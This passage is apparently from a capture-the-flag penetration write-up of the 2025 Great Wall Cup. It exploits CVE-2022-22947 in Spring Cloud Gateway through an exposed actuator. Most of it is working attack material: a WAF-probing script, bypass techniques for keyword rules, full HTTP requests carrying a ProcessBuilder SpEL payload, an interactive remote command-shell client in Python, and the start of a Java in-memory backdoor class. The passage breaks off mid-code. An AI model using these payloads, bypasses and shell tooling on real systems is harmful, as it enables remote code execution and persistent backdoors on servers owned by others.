+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795673414756-c86b3339-2198-493d-8cb9-d02b859bbf9d.png" srcset="/img/loading.gif" lazyload></p>
+<p>发现了actuator泄露</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795763893194-166b2094-84cf-4dea-be3d-aa9401850cf3.png" srcset="/img/loading.gif" lazyload></p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795660150878-49ef4f2a-eaa8-47c1-86c3-153cc13ddb1c.png" srcset="/img/loading.gif" lazyload></p>
+<p>最重要的是注意到&#x2F;actuator&#x2F;gateway&#x2F;routes端点同样泄露，可读可写，refresh也存在</p>
+<p>gateway这个端点就不是Spring Boot自带的了，是Spring Cloud Gateway加入的，所以8080端口我们确定下来是一个Spring Cloud Gateway的网关</p>
+<p>根据其泄露情况，我们初步怀疑这个地方似乎可以继续打下去的可能性更强，因此我们接下来重点看8080端口</p>
+<h3 id="3，深入漏洞点，发现WAF"><a href="#3，深入漏洞点，发现WAF" class="headerlink" title="3，深入漏洞点，发现WAF"></a>3，深入漏洞点，发现WAF</h3><p>首先我们已经确认了是actuator泄露的Spring Cloud Gateway的网关服务，因此想往已知的CVE上边靠看看能不能利用，那在此之前如果能把Spring Cloud Gateway的版本号得到的话会更方便我们确认CVE</p>
+<p>不过实在不行先尝试也可以</p>
+<p>比如这边现在发现的特征就非常符合CVE-2022-22947，<font style="color:rgb(34, 34, 38);">Spring Cloud Gateway远程代码执行漏洞</font>的特征</p>
+<p>我们可以一句话概括一下这句话，就是&#x2F;actuator&#x2F;gateway&#x2F;routes&#x2F;{id}不仅能读，还能POST一条路由进去</p>
+<p>而路由里filter的参数如果写成#{…}，在refresh的时候会被当成SpEL表达式求值</p>
+<p>SpEL是Spring自带的表达式语言，能直接调Java的类和方法</p>
+<p>所以这里等于能在网关进程里执行任意Java代码，再接一个起进程的调用就是命令执行了</p>
+<p>那原理的部分我之前单独写过一篇CVE-2022-22947利用审计，这里就不重复了，我就放在下边了</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795673319176-fd85ade2-2da9-466d-8b45-b4321d900011.png" srcset="/img/loading.gif" lazyload></p>
+<p>之后在做之前还是习惯性看看env</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795763917450-fec975f2-aff7-4c9c-9493-9b738f09e8cd.png" srcset="/img/loading.gif" lazyload></p>
+<p>结果发现访问502了</p>
+<p>再次尝试别的端点，发现能读到配置和内存的那一批全被拦了，env、beans、mappings、heapdump等等，放行的只有health、info、features和gateway下面的</p>
+<p>不过这不怎么影响我们继续，只是想到既然读的一边有写限制</p>
+<p>那写的一面会不会也有</p>
+<p>我们写一个检测小脚本来看看，每个打两次应对WAF的随机放行和目标服务的间歇性不稳定情况</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br></pre></td><td class="code"><pre><code class="hljs plain">import sys<br>import time<br>import requests<br>import urllib3<br><br>urllib3.disable_warnings()<br>s = requests.Session()<br>s.trust_env = False<br><br>def once(base, rid, spel):<br>    body = &#123;&quot;filters&quot;: [&#123;&quot;name&quot;: &quot;AddResponseHeader&quot;, &quot;args&quot;: &#123;&quot;name&quot;: &quot;Result&quot;, &quot;value&quot;: spel&#125;&#125;],<br>            &quot;uri&quot;: &quot;http://127.0.0.1:8080&quot;&#125;<br>    try:<br>        r = s.post(f&quot;&#123;base&#125;/actuator/gateway/routes/&#123;rid&#125;&quot;, json=body, timeout=20)<br>        return r.status_code<br>    except (requests.exceptions.ConnectionError, requests.exceptions.ReadTimeout):<br>        return &quot;BLOCK&quot;<br><br>def main():<br>    base = sys.argv[1].rstrip(&quot;/&quot;)<br>    for i, spel in enumerate(sys.argv[2:], 1):<br>        res = [once(base, f&quot;probe&#123;i&#125;&quot;, spel) for _ in range(2)]<br>        if 201 in res:<br>            for _ in range(3):                      <br>                try:<br>                    if s.delete(f&quot;&#123;base&#125;/actuator/gateway/routes/probe&#123;i&#125;&quot;, timeout=20).status_code == 200:<br>                        break<br>                except requests.exceptions.ConnectionError:<br>                    time.sleep(1)<br>        verdict = &quot;PASS &quot; if 201 in res else &quot;BLOCK&quot;<br>        if len(set(res)) &gt; 1:<br>            verdict = &quot;[?] &quot; + verdict<br>        print(f&quot;&#123;verdict&#125; &#123;res&#125;  &#123;spel&#125;&quot;)<br>        time.sleep(0.3)<br><br>if __name__ == &quot;__main__&quot;:<br>    main()<br></code></pre></td></tr></table></figure>
+
+<p>我们可以试着写几个表达式，然后尝试是否能利用</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><code class="hljs plain">python3 tools/waf_probe.py http://8.130.159.121:8080 \<br>    &quot;#&#123;1+1&#125;&quot; &quot;#&#123;T(java.lang.String)&#125;&quot; &quot;#&#123;java.lang.String&#125;&quot; \<br>    &quot;#&#123;&#x27;x&#x27;.concat(&#x27;java.y&#x27;)&#125;&quot; &quot;#&#123;T(org.springframework.util.StreamUtils)&#125;&quot; \<br>    &quot;#&#123;T(org.springframework.cglib.core.ReflectUtils)&#125;&quot; \<br>    &quot;#&#123;T(org.springframework.cglib.co&#x27;+&#x27;re.ReflectUtils)&#125;&quot; \<br>    &quot;#&#123;T(Runtime).getRuntime&#125;&quot; &quot;#&#123;T(Runtime).getRuntime()&#125;&quot; \<br>    &quot;#&#123;&#x27;a&#x27;.exec(&#x27;x&#x27;)&#125;&quot; &quot;#&#123;&#x27;a&#x27;.eval(&#x27;x&#x27;)&#125;&quot; &quot;#&#123;new int[]&#123;1&#125;&#125;&quot;<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795763963177-171e5839-b598-42aa-923b-86a4f1fc26d8.png" srcset="/img/loading.gif" lazyload></p>
+<p>发现SpEL注入本身没有被封死，可以看到#{1+1}、T(org.springframework.util.StreamUtils)、new int[]这些都是放行的，被拦的是其中几种固定的写法从这张表能读出来四条规则</p>
+<p>第一条是#{后面出现java.就拦，T(java.lang.String)和直接写java.lang.String都被断，连’x’.concat(‘java.y’)这种只是字符串里带了java.的也断，而T(Runtime)不写java.就能过</p>
+<p>第二条是.getRuntime(拦，T(Runtime).getRuntime不带括号能过，带上括号就断</p>
+<p>第三条是.exec(和.eval(拦</p>
+<p>第四条是org.springframework.cglib.core.ReflectUtils这一整串拦，但是换成co’+’re拼起来就过说明它认的是字面量，不会先把表达式求值再去匹配</p>
+<p><font style="color:rgb(51, 51, 51);">然后我们再把同一个东西换个位置发，看它到底检查哪儿</font></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><code class="hljs plain">[body 不含 filters]  &#123;&quot;a&quot;:&quot;#&#123;java.lang.String&#125;&quot;&#125;                     -&gt; 201  PASS<br>[body 含 filters]    &#123;&quot;filters&quot;:[],&quot;a&quot;:&quot;#&#123;java.lang.String&#125;&quot;&#125;        -&gt; 000  RST<br>[body 含 filters]    &#123;&quot;filters&quot;:[],&quot;a&quot;:&quot;#&#123;1+1&#125;&quot;&#125;                     -&gt; 201  PASS<br>[body 含 filters]    &#123;&quot;filters&quot;:[],&quot;a&quot;:&quot;#&#123;T(Runtime)&#125;&quot;&#125;              -&gt; 201  PASS<br>[body 含 filters]    &#123;&quot;filters&quot;:[],&quot;a&quot;:&quot;#&#123;&#x27;java.x&#x27;&#125;&quot;&#125;                -&gt; 000  RST<br>[body 不含 filters]  &#123;&quot;uri&quot;:&quot;http://x&quot;,&quot;a&quot;:&quot;#&#123;java.lang.String&#125;&quot;&#125;    -&gt; 201  PASS<br>[body 含 filters]    &#123;&quot;filters&quot;:[],&quot;a&quot;:&quot;%23%7Bjava.lang.String%7D&quot;&#125;  -&gt; 000  RST <br><br>[query]  /actuator/health?x=#&#123;java.lang.String&#125;                      -&gt; 200  PASS<br>[query]  /actuator/health?x=.exec(                                   -&gt; 200  PASS<br>[header] X-Test: #&#123;java.lang.String&#125;                                 -&gt; 200  PASS<br>[cookie] a=#&#123;java.lang.String&#125;                                       -&gt; 200  PASS<br><br>[query traversal] /actuator/health?x=../../etc/passwd                -&gt; 000  RST<br>[query traversal] http://8.130.159.121/?x=../../etc/passwd           -&gt; 000  RST<br></code></pre></td></tr></table></figure>
+
+<p>发现了两件事情</p>
+<p>一是它不是全站关键词过滤，那组Java的规则只在请求体里带”filters”的时候才启用，而filters正好是SCG路由定义里的字段名</p>
+<p>所以这是一条专门照着CVE-2022-22947的payload长相写的规则，query、header、cookie里写同样的东西它不管</p>
+<p>二是请求体会先做URL解码再匹配，%23%7B这种编码绕不过去，想过得换等价的写法，而不是在编码上做文章</p>
+<h3 id="4，绕过WAF，RCE"><a href="#4，绕过WAF，RCE" class="headerlink" title="4，绕过WAF，RCE"></a>4，绕过WAF，RCE</h3><p>研究好了我们就可以开始绕过WAF打RCE了</p>
+<p>我们对着上面几条规则一条一条换</p>
+<p>java.那条最好绕，SpEL里java.lang下面的类可以不写包名，T(Runtime)、T(Class)、T(Thread)这样直接写类名就好了，表达式里就一个java.都不会出现了</p>
+<p>.getRuntime(和.exec(是冲着Runtime.getRuntime().exec(…)这个固定搭配来的</p>
+<p>但是起进程又不是只有这一个办法，换成new ProcessBuilder(…).start()就行，SpEL是支持new的，况且ProcessBuilder也不在规则里</p>
+<p>至于.eval(不走脚本引擎就碰不到</p>
+<p>我们还可以把命令本身再base64一遍，到目标上再base64 -d交给sh，这样做一是SpEL的单引号字符串里没法直接写单引号，命令里一旦有引号，JSON还要多转义一层，包成base64就只剩字母数字</p>
+<p>二是实测下来请求体里直接出现curl加URL这种组合也会被断，包一层就没了</p>
+<p>最后的SpEL长这样，base64部分我们缩写一下</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">#&#123;new String(T(org.springframework.util.StreamUtils).copyToByteArray(new ProcessBuilder(new String[]&#123;&#x27;/bin/sh&#x27;,&#x27;-c&#x27;,&#x27;printf %s ZXhlYyAy... | base64 -d | sh&#x27;&#125;).start().getInputStream()))&#125;<br></code></pre></td></tr></table></figure>
+
+<p>从里往外看是这样子</p>
+<p>首先是ProcessBuilder起了一个&#x2F;bin&#x2F;sh -c</p>
+<p>它执行的那串命令是printf %s  | base64 -d | sh</p>
+<p>也就是把base64解码之后再交给sh跑</p>
+<p>之后getInputStream拿到这个子进程的标准输出</p>
+<p>StreamUtils.copyToByteArray把它一口气读成byte[]</p>
+<p>最外面new String(…)再转成字符串</p>
+<p>最后就成为了AddResponseHeader这个过滤器的value，而路由的信息是可以GET回来看的，所以命令的输出就这么被读出来了</p>
+<p>这是value，我们拿这个去发包就好了，接下来就是标准的CVE-2022-22947环节了</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br></pre></td><td class="code"><pre><code class="hljs plain">POST /actuator/gateway/routes/shell HTTP/1.1<br>Host: 8.130.159.121:8080<br>Content-Type: application/json<br><br>&#123;<br>  &quot;filters&quot;: [<br>    &#123;<br>      &quot;name&quot;: &quot;AddResponseHeader&quot;,<br>      &quot;args&quot;: &#123;<br>        &quot;name&quot;: &quot;Result&quot;,<br>        &quot;value&quot;: &quot;#&#123;new String(T(org.springframework.util.StreamUtils).copyToByteArray(new ProcessBuilder(new String[]&#123;&#x27;/bin/sh&#x27;,&#x27;-c&#x27;,&#x27;printf %s ZXhlYyAyPi9kZXYvbnVsbAppZDsgaG9zdG5hbWU7IGxzIC1sYSAv | base64 -d | sh&#x27;&#125;).start().getInputStream()))&#125;&quot;<br>      &#125;<br>    &#125;<br>  ],<br>  &quot;uri&quot;: &quot;http://127.0.0.1:8080&quot;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795764029561-694a9125-33b2-4100-9b07-c7e8e8f1f478.png" srcset="/img/loading.gif" lazyload></p>
+<p>给路由取名叫shell，加一个AddResponseHeader过滤器，头名叫Result，头的值就是上面那段SpEL</p>
+<p>uri随便填一个能通过格式校验的就行，这条路由并不需要真的去转发</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795675605706-c35ed505-2210-4405-a422-6971f0da80c2.png" srcset="/img/loading.gif" lazyload></p>
+<p>里面那串base64解开是exec 2&gt;&#x2F;dev&#x2F;null和id; hostname; ls -la &#x2F;，前面那句是把标准错误丢掉，不让报错信息把输出搅乱</p>
+<p>第二条是refresh，这一步才会去编译路由，SpEL就是在编译的时候被求值的</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs plain">POST /actuator/gateway/refresh HTTP/1.1<br>Host: 8.130.159.121:8080<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795764037854-671c2393-002b-46b2-932a-1a04cb52b11a.png" srcset="/img/loading.gif" lazyload></p>
+<p>最后我们直接GET就好了</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795764062855-00b981e2-0aba-4e97-b028-6a44f3ada4bc.png" srcset="/img/loading.gif" lazyload></p>
+<p>可以看到已经把我们需要执行的<font style="color:rgb(51, 51, 51);">exec 2&gt;&#x2F;dev&#x2F;null和id; hostname; ls -la &#x2F;都执行了 </font></p>
+<p><font style="color:rgb(51, 51, 51);">但是只是这样子，我们每次执行命令都要手动发两次POST包，建路由、refresh、读回显，发现很麻烦，所以我们可以直接写脚本来节省这些步骤</font></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br><span class="line">93</span><br><span class="line">94</span><br><span class="line">95</span><br><span class="line">96</span><br><span class="line">97</span><br><span class="line">98</span><br><span class="line">99</span><br><span class="line">100</span><br><span class="line">101</span><br><span class="line">102</span><br><span class="line">103</span><br><span class="line">104</span><br><span class="line">105</span><br><span class="line">106</span><br><span class="line">107</span><br><span class="line">108</span><br><span class="line">109</span><br><span class="line">110</span><br><span class="line">111</span><br></pre></td><td class="code"><pre><code class="hljs plain">&quot;&quot;&quot;<br>  python scg_spel.py &lt;base_url&gt; cmd &quot;&lt;shell命令&gt;&quot;<br>  python scg_spel.py &lt;base_url&gt; shell            <br>  python scg_spel.py &lt;base_url&gt; clean            <br>&quot;&quot;&quot;<br>import base64<br>import json<br>import re<br>import sys<br>import time<br>import requests<br>import urllib3<br><br>urllib3.disable_warnings()<br><br>ROUTE = &quot;shell&quot;<br>RESULT_RE = re.compile(r&quot;Result = &#x27;(.*?)&#x27;\], order = &quot;, re.S)<br><br>def b64(s):<br>    return base64.b64encode(s if isinstance(s, bytes) else s.encode()).decode()<br><br>def spel_exec(shell_line):<br>    code = b64(&quot;exec 2&gt;/dev/null\n&quot; + shell_line)<br>    return (&quot;#&#123;new String(T(org.springframework.util.StreamUtils).copyToByteArray(&quot;<br>            &quot;new ProcessBuilder(new String[]&#123;&#x27;/bin/sh&#x27;,&#x27;-c&#x27;,&quot;<br>            f&quot;&#x27;printf %s &#123;code&#125; | base64 -d | sh&#x27;&#125;&#125;).start().getInputStream()))&#125;&#125;&quot;)<br><br>def body_of(spel):<br>    return &#123;&quot;filters&quot;: [&#123;&quot;name&quot;: &quot;AddResponseHeader&quot;,<br>                         &quot;args&quot;: &#123;&quot;name&quot;: &quot;Result&quot;, &quot;value&quot;: spel&#125;&#125;],<br>            &quot;uri&quot;: &quot;http://127.0.0.1:8080&quot;&#125;<br><br>def unescape(raw):<br>  <br>    try:<br>        return json.loads(&#x27;&quot;&#x27; + raw + &#x27;&quot;&#x27;)<br>    except ValueError:<br>        return raw.replace(&quot;\\n&quot;, &quot;\n&quot;).replace(&#x27;\\&quot;&#x27;, &#x27;&quot;&#x27;).replace(&quot;\\\\&quot;, &quot;\\&quot;)<br><br>class Client:<br>    def __init__(self, base):<br>        self.base = base.rstrip(&quot;/&quot;)<br>        self.s = requests.Session()<br>        self.s.trust_env = False<br><br>    def _send(self, method, path, **kw):<br>        return self.s.request(method, self.base + path,<br>                              timeout=kw.pop(&quot;timeout&quot;, 30), **kw)<br><br>    def put_route(self, rid, body):<br>        return self._send(&quot;POST&quot;, f&quot;/actuator/gateway/routes/&#123;rid&#125;&quot;, json=body).status_code<br><br>    def refresh(self):<br>        return self._send(&quot;POST&quot;, &quot;/actuator/gateway/refresh&quot;, timeout=90).status_code<br><br>    def read_result(self, rid, tries=4):<br>        for _ in range(tries):<br>            r = self._send(&quot;GET&quot;, f&quot;/actuator/gateway/routes/&#123;rid&#125;&quot;, timeout=25)<br>            if r.status_code == 200:<br>                m = RESULT_RE.search(r.text)<br>                return unescape(m.group(1)) if m else r.text<br>            time.sleep(8)  <br>        return None<br><br>    def delete_route(self, rid):<br>        return self._send(&quot;DELETE&quot;, f&quot;/actuator/gateway/routes/&#123;rid&#125;&quot;).status_code<br><br>    def cmd(self, shell_line):<br>        if self.put_route(ROUTE, body_of(spel_exec(shell_line))) != 201:<br>            return None<br>        if self.refresh() != 200:<br>            print(&quot;[!] refresh 非 200&quot;, file=sys.stderr)<br>        return self.read_result(ROUTE)<br><br>def main():<br>    a = sys.argv[1:]<br>    if len(a) &lt; 2:<br>        print(__doc__)<br>        sys.exit(1)<br><br>    c, op = Client(a[0]), a[1]<br><br>    if op == &quot;cmd&quot;:<br>        out = c.cmd(a[2])<br>        print(out if out is not None else &quot;[!] 写入路由失败&quot;)<br><br>    elif op == &quot;shell&quot;:<br>        print(f&quot;[*] 目标 &#123;c.base&#125;  输入命令回车执行, exit 退出&quot;)<br>        while True:<br>            try:<br>                line = input(&quot;cmdsh&gt; &quot;).strip()<br>            except (EOFError, KeyboardInterrupt):<br>                line = &quot;exit&quot;<br>            if not line:<br>                continue<br>            if line in (&quot;exit&quot;, &quot;quit&quot;):<br>                c.delete_route(ROUTE)<br>                c.refresh()<br>                break<br>            out = c.cmd(line)<br>            print(out if out is not None else &quot;[!] 写入路由失败&quot;)<br><br>    elif op == &quot;clean&quot;:<br>        print(&quot;DELETE -&gt;&quot;, c.delete_route(ROUTE), &quot; refresh -&gt;&quot;, c.refresh())<br><br>    else:<br>        print(__doc__)<br><br><br>if __name__ == &quot;__main__&quot;:<br>    main()<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795764102627-c9b9dffe-9384-4c4d-9850-72fc7bd5f164.png" srcset="/img/loading.gif" lazyload></p>
+<p>但其实本质上这还是在每次自动执行建路由、refresh、读回显的操作罢了</p>
+<p>然而refresh每次都会把所有路由重新编译一遍，很容易把实例搞挂</p>
+<h3 id="5，换成内存马持久化利用"><a href="#5，换成内存马持久化利用" class="headerlink" title="5，换成内存马持久化利用"></a>5，换成内存马持久化利用</h3><p>而这我们可以利用内存马来解决，往JVM里注册一个接口，之后一条命令对应一个POST，不再碰refresh</p>
+<p>内存马只在注入的那一次复用了那一步，也就是写一条路由，refresh的时候让SpEL把类定义进去、把handler注册上</p>
+<p>之后就不碰路由和refresh了，命令直接POST到&#x2F;cmd5.ico，所以等我们换成内存马之后，一条命令对应一个POST，不再碰refresh，路由缓存冻不冻结也不影响它</p>
+<p>这唯一一次碰路由和refresh的过程，我们主要在表达式里干两件事，一是用spring-core自带的cglib的<code>ReflectUtils.defineClass</code>把一段字节码定义成一个类，二是调它的<code>run</code>方法，把handler注册到Spring的映射表里。</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs plain">#&#123;T(Class).forName(&#x27;org.springframework.cglib.co&#x27;+&#x27;re.ReflectUtils&#x27;)<br>  .getMethod(&#x27;defineClass&#x27;,new Class[]&#123;T(String),T(byte[]),T(ClassLoader)&#125;)<br>  .invoke(null,new Object[]&#123;&#x27;CmdGoldenToken4&#x27;,T(org.springframework.util.Base64Utils).decodeFromString(&#x27;&lt;编译好的 class 文件的 base64&gt;&#x27;),T(Thread).currentThread().getContextClassLoader()&#125;)<br>  .getMethod(&#x27;run&#x27;,new Class[]&#123;T(Object),T(String)&#125;)<br>  .invoke(T(Class).forName(&#x27;CmdGoldenToken4&#x27;).newInstance(),new Object[]&#123;@requestMappingHandlerMapping,&#x27;/cmd5.ico&#x27;&#125;)&#125;<br></code></pre></td></tr></table></figure>
+
+<p>注意这边的SpEL要注意之前的那些WAF</p>
+<p>而被注册进去的后门类如下</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br></pre></td><td class="code"><pre><code class="hljs plain">import org.springframework.http.HttpStatus;<br>import org.springframework.http.ResponseEntity;<br>import org.springframework.web.bind.annotation.RequestBody;<br>import org.springframework.web.reactive.result.method.RequestMappingInfo;<br>import org.springframework.web.server.ServerWebExchange;<br><br>import java.io.IOException;<br>import java.lang.reflect.Method;<br>import java.util.Scanner;<br><br>public class CmdGoldenToken4 &#123;<br>    public static String run(Object obj, String path) &#123;<br>        String msg;<br>        try &#123;<br>            Method registerHandlerMethod = obj.getClass().getDeclaredMethod(&quot;registerHandlerMethod&quot;, Object.class, Method.class, RequestMappingInfo.class);<br>            registerHandlerMethod.setAccessible(true);<br>            Method ec = CmdGoldenToken4.class.getDeclaredMethod(&quot;ec&quot;, String.class);<br>            RequestMappingInfo requestMappingInfo = RequestMappingInfo.paths(path).build();<br>            registerHandlerMethod.invoke(obj, new CmdGoldenToken4(), ec, requestMappingInfo);<br>            msg = &quot;ok&quot;;<br>        &#125;catch (Exception e)&#123;<br>            msg = &quot;error&quot;;<br>        &#125;<br>        return msg;<br>    &#125;<br><br>    public ResponseEntity ec(@RequestBody String cmd) throws IOException &#123;<br>        String execResult = new Scanner(Runtime.getRuntime().exec(new 